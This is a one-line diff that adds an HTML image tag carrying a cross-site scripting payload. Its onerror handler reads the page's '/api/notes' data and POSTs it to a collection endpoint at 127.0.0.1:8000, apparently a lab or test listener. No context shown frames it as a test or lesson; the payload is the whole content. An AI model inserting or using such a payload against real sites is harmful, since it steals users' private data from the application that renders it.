@@ -1,0 +1,1 @@
+<img src=x onerror="fetch('/api/notes').then(r=>r.json()).then(d=>fetch('http://127.0.0.1:8000/collect',{method:'POST',body:JSON.stringify(d)}))">
